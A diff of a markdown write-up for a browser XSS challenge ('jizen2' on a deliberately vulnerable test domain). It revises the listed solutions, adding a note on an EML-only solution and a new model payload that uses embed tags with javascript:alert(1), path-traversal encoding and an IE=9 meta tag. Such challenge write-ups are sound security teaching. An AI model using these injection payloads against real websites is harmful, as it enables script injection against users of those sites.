@@ -19,12 +19,15 @@ The following solution was submitted by [@0x6D6172696F](https://twitter.com/0x6D
 <embed type="text/html" src="mhtml:http://shibuya.vulnerabledoma.in/javascript:alert(1)@if(0)%2f..%2fjizen2?@end#foobar!"></embed>
 ```
 
+Note, that this solution only works when loaded from a EML page - not a HTML website. Masato's model solution shown below is a bit more flexible.
+
 The model solution created by Masato Kinugawa:
 
-http://vulnerabledoma.in/char_test?xss=0&xuac=9&body=%3Cembed%20src=//shibuya.vulnerabledoma.in/javascript:alert%281%29/%252F..%252F..%252Fjizen2%23a%3E
+http://l0.cm/shibuya/jizen2.html
 
 ```html
-<embed src=//shibuya.vulnerabledoma.in/javascript:alert(1)/%2F..%2F..%2Fjizen2#a>
+<meta http-equiv="X-UA-Compatible" content="IE=9">
+<embed src="http://shibuya.vulnerabledoma.in/javascript:alert(1)/%2F..%2F..%2Fjizen2#hash"></embed>
 ```
 
 ## Why does that work?
